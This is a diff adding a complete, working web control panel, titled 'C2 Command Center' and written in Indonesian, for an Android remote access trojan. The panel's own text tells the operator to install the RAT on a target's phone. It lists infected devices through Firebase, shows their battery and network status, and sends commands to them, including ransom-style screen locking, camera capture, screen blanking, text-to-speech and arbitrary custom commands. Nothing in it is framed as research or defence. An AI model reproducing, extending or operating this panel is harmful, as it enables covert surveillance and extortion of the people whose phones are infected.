@@ -1,0 +1,399 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<title>C2 Command Center</title>
+<script src="https://cdn.tailwindcss.com"></script>
+<script src="./config.js"></script>
+<style>
+  html, body { background: #0a0a0f; color: #e5e5e5; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; }
+  body { -webkit-tap-highlight-color: transparent; }
+  .glass { background: rgba(20, 20, 30, 0.7); backdrop-filter: blur(14px); border: 1px solid rgba(255,255,255,0.08); }
+  .gradient-text { background: linear-gradient(135deg, #ff2d55, #ff9500); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+  .btn-primary { background: linear-gradient(135deg, #ff2d55, #ff3b30); }
+  .btn-primary:active { transform: scale(0.97); }
+  .btn-secondary { background: rgba(255,255,255,0.08); }
+  .btn-secondary:active { background: rgba(255,255,255,0.14); }
+  .device-card { transition: all 0.2s; }
+  .device-card:active { transform: scale(0.98); background: rgba(255,255,255,0.1); }
+  .console-line { font-family: 'SF Mono', Consolas, monospace; font-size: 11px; line-height: 1.5; }
+  .pulse-dot { width: 8px; height: 8px; border-radius: 50%; background: #10b981; box-shadow: 0 0 12px #10b981; animation: pulse 2s infinite; }
+  @keyframes pulse { 0%,100% { opacity: 1; } 50% { opacity: 0.4; } }
+  .cmd-btn { transition: all 0.15s; }
+  .cmd-btn:active { transform: scale(0.95); }
+  .fade-in { animation: fadeIn 0.3s ease; }
+  @keyframes fadeIn { from { opacity: 0; transform: translateY(8px); } to { opacity: 1; transform: translateY(0); } }
+  .scrollbar-thin::-webkit-scrollbar { width: 4px; height: 4px; }
+  .scrollbar-thin::-webkit-scrollbar-thumb { background: rgba(255,255,255,0.15); border-radius: 2px; }
+  input, textarea { outline: none; }
+  input:focus, textarea:focus { border-color: #ff2d55 !important; box-shadow: 0 0 0 3px rgba(255,45,85,0.15); }
+</style>
+</head>
+<body class="min-h-screen">
+
+<!-- LOADING -->
+<div id="loading" class="fixed inset-0 flex items-center justify-center z-50 bg-[#0a0a0f]">
+  <div class="text-center">
+    <div class="w-12 h-12 border-4 border-[#ff2d55] border-t-transparent rounded-full animate-spin mx-auto mb-4"></div>
+    <div class="text-sm text-gray-400">Memuat database...</div>
+  </div>
+</div>
+
+<!-- MAIN VIEW (LIST DEVICE) -->
+<div id="view-list" class="hidden min-h-screen">
+  <!-- HEADER -->
+  <header class="sticky top-0 z-40 glass">
+    <div class="px-5 py-4 flex items-center justify-between">
+      <div>
+        <h1 class="text-xl font-bold gradient-text">C2 Command Center</h1>
+        <p class="text-xs text-gray-500 mt-0.5">Firebase Realtime</p>
+      </div>
+      <div class="flex items-center gap-2">
+        <span class="pulse-dot"></span>
+        <span class="text-xs text-emerald-400 font-medium">LIVE</span>
+      </div>
+    </div>
+  </header>
+
+  <main class="px-4 py-5 max-w-2xl mx-auto">
+    <div class="mb-4 flex items-center justify-between">
+      <h2 class="text-sm font-semibold text-gray-400 uppercase tracking-wider">Device Terhubung</h2>
+      <button id="btn-refresh-list" class="text-xs text-[#ff2d55] font-medium">Refresh</button>
+    </div>
+    <div id="device-list" class="space-y-3"></div>
+    <div id="empty-devices" class="hidden text-center py-16">
+      <div class="text-5xl mb-3">📱</div>
+      <p class="text-gray-400 text-sm">Belum ada device terhubung</p>
+      <p class="text-gray-600 text-xs mt-1">Install RAT di HP target, tunggu 5 detik</p>
+    </div>
+  </main>
+</div>
+
+<!-- DEVICE CONTROL VIEW -->
+<div id="view-control" class="hidden min-h-screen">
+  <!-- HEADER -->
+  <header class="sticky top-0 z-40 glass">
+    <div class="px-4 py-3 flex items-center gap-3">
+      <button id="btn-back" class="w-9 h-9 rounded-full btn-secondary flex items-center justify-center text-lg">←</button>
+      <div class="flex-1 min-w-0">
+        <h2 id="device-title" class="text-base font-semibold truncate">—</h2>
+        <p id="device-subtitle" class="text-xs text-gray-500 truncate">—</p>
+      </div>
+      <div class="pulse-dot"></div>
+    </div>
+  </header>
+
+  <main class="px-4 py-4 max-w-2xl mx-auto pb-20">
+
+    <!-- STATUS GRID -->
+    <div class="grid grid-cols-3 gap-2 mb-4">
+      <div class="glass rounded-2xl p-3 text-center">
+        <div class="text-xs text-gray-500 mb-1">Baterai</div>
+        <div id="st-battery" class="text-lg font-bold text-white">—</div>
+      </div>
+      <div class="glass rounded-2xl p-3 text-center">
+        <div class="text-xs text-gray-500 mb-1">Layar</div>
+        <div id="st-screen" class="text-lg font-bold text-white">—</div>
+      </div>
+      <div class="glass rounded-2xl p-3 text-center">
+        <div class="text-xs text-gray-500 mb-1">Net</div>
+        <div id="st-network" class="text-sm font-bold text-white">—</div>
+      </div>
+    </div>
+
+    <!-- QUICK CMD -->
+    <div class="mb-4">
+      <h3 class="text-xs font-semibold text-gray-400 uppercase tracking-wider mb-2 px-1">Quick Command</h3>
+      <div class="grid grid-cols-2 gap-2">
+        <button data-cmd="/tts halo tes" class="cmd-btn btn-secondary rounded-xl p-3 text-left">
+          <div class="text-lg mb-1">🗣️</div>
+          <div class="text-xs font-medium">TTS Halo</div>
+        </button>
+        <button data-cmd="/blank 1" class="cmd-btn btn-secondary rounded-xl p-3 text-left">
+          <div class="text-lg mb-1">💡</div>
+          <div class="text-xs font-medium">Blank 1m</div>
+        </button>
+        <button data-cmd="/ransom lock 1" class="cmd-btn btn-secondary rounded-xl p-3 text-left">
+          <div class="text-lg mb-1">🔒</div>
+          <div class="text-xs font-medium">Ransom 1m</div>
+        </button>
+        <button data-cmd="/cam" class="cmd-btn btn-secondary rounded-xl p-3 text-left">
+          <div class="text-lg mb-1">📸</div>
+          <div class="text-xs font-medium">Camera</div>
+        </button>
+      </div>
+    </div>
+
+    <!-- CUSTOM CMD -->
+    <div class="mb-4">
+      <h3 class="text-xs font-semibold text-gray-400 uppercase tracking-wider mb-2 px-1">Custom Command</h3>
+      <div class="glass rounded-2xl p-3">
+        <textarea id="custom-cmd" rows="2" placeholder="/tts halo apa kabar"
+          class="w-full bg-transparent border border-white/10 rounded-lg p-2 text-sm resize-none"></textarea>
+        <button id="btn-send-cmd" class="btn-primary w-full mt-2 py-2.5 rounded-lg text-sm font-semibold text-white">
+          Kirim Command
+        </button>
+      </div>
+    </div>
+
+    <!-- CONSOLE -->
+    <div class="mb-4">
+      <div class="flex items-center justify-between mb-2 px-1">
+        <h3 class="text-xs font-semibold text-gray-400 uppercase tracking-wider">Console</h3>
+        <button id="btn-clear-console" class="text-xs text-gray-500">Clear</button>
+      </div>
+      <div id="console" class="glass rounded-2xl p-3 h-64 overflow-y-auto scrollbar-thin">
+        <div class="console-line text-gray-500">— belum ada command —</div>
+      </div>
+    </div>
+
+  </main>
+</div>
+
+<!-- TOAST -->
+<div id="toast" class="fixed bottom-6 left-1/2 -translate-x-1/2 glass px-4 py-2 rounded-full text-sm hidden z-50"></div>
+
+<script>
+const CFG = window.C2_CONFIG;
+let devices = [];
+let currentDeviceId = null;
+let consoleLines = [];
+let pollTimer = null;
+
+// === Firebase REST helpers ===
+function fbUrl(path) {
+  let base = CFG.firebaseUrl.replace(/\/$/, '');
+  let url = base + '/' + path + '.json';
+  if (CFG.firebaseSecret) url += '?auth=' + encodeURIComponent(CFG.firebaseSecret);
+  return url;
+}
+
+async function fbGet(path) {
+  const r = await fetch(fbUrl(path));
+  if (!r.ok) throw new Error('GET ' + r.status);
+  const t = await r.text();
+  if (!t || t === 'null') return null;
+  return JSON.parse(t);
+}
+
+async function fbPost(path, data) {
+  const r = await fetch(fbUrl(path), {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(data),
+  });
+  if (!r.ok) throw new Error('POST ' + r.status);
+  return r.json();
+}
+
+// === Toast ===
+function toast(msg, color = 'text-white') {
+  const el = document.getElementById('toast');
+  el.textContent = msg;
+  el.className = 'fixed bottom-6 left-1/2 -translate-x-1/2 glass px-4 py-2 rounded-full text-sm z-50 ' + color;
+  el.classList.remove('hidden');
+  clearTimeout(el._t);
+  el._t = setTimeout(() => el.classList.add('hidden'), 2500);
+}
+
+// === Time ago ===
+function timeAgo(ts) {
+  if (!ts) return '—';
+  const diff = Date.now() - ts;
+  if (diff < 60000) return Math.floor(diff / 1000) + 'd lalu';
+  if (diff < 3600000) return Math.floor(diff / 60000) + 'm lalu';
+  if (diff < 86400000) return Math.floor(diff / 3600000) + 'j lalu';
+  return Math.floor(diff / 86400000) + 'h lalu';
+}
+
+// === Load list device ===
+async function loadDevices() {
+  try {
+    const data = await fbGet('devices');
+    devices = [];
+    if (data) {
+      for (const [id, d] of Object.entries(data)) {
+        devices.push({
+          id,
+          model: d.info?.model || id,
+          lastSeen: d.info?.last_seen || 0,
+          status: d.status || {},
+        });
+      }
+      devices.sort((a, b) => (b.lastSeen || 0) - (a.lastSeen || 0));
+    }
+    renderDeviceList();
+  } catch (e) {
+    console.error(e);
+    toast('Gagal load device: ' + e.message, 'text-red-400');
+  }
+}
+
+function renderDeviceList() {
+  const list = document.getElementById('device-list');
+  const empty = document.getElementById('empty-devices');
+  list.innerHTML = '';
+  if (devices.length === 0) {
+    empty.classList.remove('hidden');
+    return;
+  }
+  empty.classList.add('hidden');
+  devices.forEach(d => {
+    const online = Date.now() - d.lastSeen < 60000;
+    const el = document.createElement('div');
+    el.className = 'device-card glass rounded-2xl p-4 cursor-pointer fade-in';
+    el.innerHTML = `
+      <div class="flex items-center justify-between mb-2">
+        <div class="flex items-center gap-2">
+          <span class="${online ? 'pulse-dot' : 'w-2 h-2 rounded-full bg-gray-600'}"></span>
+          <h3 class="font-semibold text-white">${escapeHtml(d.model)}</h3>
+        </div>
+        <span class="text-xs ${online ? 'text-emerald-400' : 'text-gray-500'}">${online ? 'ONLINE' : 'OFFLINE'}</span>
+      </div>
+      <div class="text-xs text-gray-500 font-mono">${d.id}</div>
+      <div class="text-xs text-gray-600 mt-1">${timeAgo(d.lastSeen)}</div>
+    `;
+    el.onclick = () => openDevice(d.id);
+    list.appendChild(el);
+  });
+}
+
+function escapeHtml(s) {
+  return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+}
+
+// === Open device ===
+async function openDevice(id) {
+  currentDeviceId = id;
+  document.getElementById('view-list').classList.add('hidden');
+  document.getElementById('view-control').classList.remove('hidden');
+  const d = devices.find(x => x.id === id);
+  document.getElementById('device-title').textContent = d?.model || id;
+  document.getElementById('device-subtitle').textContent = id;
+  consoleLines = [];
+  renderConsole();
+  loadDeviceStatus();
+  startPolling();
+}
+
+function closeDevice() {
+  currentDeviceId = null;
+  document.getElementById('view-control').classList.add('hidden');
+  document.getElementById('view-list').classList.remove('hidden');
+  stopPolling();
+  loadDevices();
+}
+
+async function loadDeviceStatus() {
+  if (!currentDeviceId) return;
+  try {
+    const data = await fbGet('devices/' + currentDeviceId);
+    if (!data) return;
+    const info = data.info || {};
+    document.getElementById('device-title').textContent = info.model || currentDeviceId;
+    document.getElementById('st-battery').textContent = data.status?.battery != null ? data.status.battery + '%' : '—';
+    document.getElementById('st-screen').textContent = data.status?.screen_on != null ? (data.status.screen_on ? 'ON' : 'OFF') : '—';
+    document.getElementById('st-network').textContent = data.status?.network || '—';
+
+    // Load results baru
+    const results = data.results || {};
+    for (const [cid, r] of Object.entries(results)) {
+      if (!consoleLines.find(x => x.cid === cid)) {
+        consoleLines.push({ cid, type: 'result', text: r.output || '(no output)', ts: r.ts || Date.now() });
+      }
+    }
+    // Load commands
+    const cmds = data.commands || {};
+    for (const [cid, c] of Object.entries(cmds)) {
+      if (!consoleLines.find(x => x.cid === cid)) {
+        consoleLines.push({ cid, type: 'cmd', text: c.type + (c.arg ? ' ' + c.arg : ''), ts: c.ts || 0, status: c.status });
+      }
+    }
+    consoleLines.sort((a, b) => (a.ts || 0) - (b.ts || 0));
+    renderConsole();
+  } catch (e) { console.error(e); }
+}
+
+function renderConsole() {
+  const c = document.getElementById('console');
+  if (consoleLines.length === 0) {
+    c.innerHTML = '<div class="console-line text-gray-500">— belum ada command —</div>';
+    return;
+  }
+  c.innerHTML = '';
+  consoleLines.forEach(line => {
+    const el = document.createElement('div');
+    el.className = 'console-line mb-1';
+    const t = new Date(line.ts || Date.now()).toLocaleTimeString('id-ID', { hour12: false });
+    if (line.type === 'cmd') {
+      el.innerHTML = `<span class="text-gray-500">${t}</span> <span class="text-[#ff9500]">→</span> <span class="text-white">${escapeHtml(line.text)}</span> <span class="text-gray-500">[${line.status || 'pending'}]</span>`;
+    } else {
+      el.innerHTML = `<span class="text-gray-500">${t}</span> <span class="text-emerald-400">←</span> <span class="text-emerald-300">${escapeHtml(line.text)}</span>`;
+    }
+    c.appendChild(el);
+  });
+  c.scrollTop = c.scrollHeight;
+}
+
+// === Send command ===
+async function sendCommand(text) {
+  if (!currentDeviceId) return;
+  const cmd = {
+    type: text.split(' ')[0],
+    arg: text.split(' ').slice(1).join(' '),
+    status: 'pending',
+    ts: Date.now(),
+  };
+  try {
+    const res = await fbPost('devices/' + currentDeviceId + '/commands', cmd);
+    consoleLines.push({ cid: res.name, type: 'cmd', text, ts: cmd.ts, status: 'pending' });
+    renderConsole();
+    toast('Command terkirim', 'text-emerald-400');
+  } catch (e) {
+    toast('Gagal: ' + e.message, 'text-red-400');
+  }
+}
+
+// === Polling ===
+function startPolling() {
+  stopPolling();
+  pollTimer = setInterval(loadDeviceStatus, CFG.pollIntervalMs || 2000);
+}
+function stopPolling() {
+  if (pollTimer) { clearInterval(pollTimer); pollTimer = null; }
+}
+
+// === Events ===
+document.getElementById('btn-back').onclick = closeDevice;
+document.getElementById('btn-refresh-list').onclick = loadDevices;
+document.getElementById('btn-clear-console').onclick = () => { consoleLines = []; renderConsole(); };
+document.getElementById('btn-send-cmd').onclick = () => {
+  const el = document.getElementById('custom-cmd');
+  const v = el.value.trim();
+  if (!v) return;
+  sendCommand(v);
+  el.value = '';
+};
+
+document.querySelectorAll('[data-cmd]').forEach(b => {
+  b.onclick = () => sendCommand(b.dataset.cmd);
+});
+
+// === Init ===
+(async () => {
+  try {
+    await loadDevices();
+    document.getElementById('loading').classList.add('hidden');
+    document.getElementById('view-list').classList.remove('hidden');
+    // Polling list tiap 5 detik
+    setInterval(() => {
+      if (!currentDeviceId) loadDevices();
+    }, 5000);
+  } catch (e) {
+    document.getElementById('loading').innerHTML = '<div class="text-red-400">Gagal load. Cek FIREBASE_URL di config.js</div>';
+  }
+})();
+</script>
+</body>
+</html>
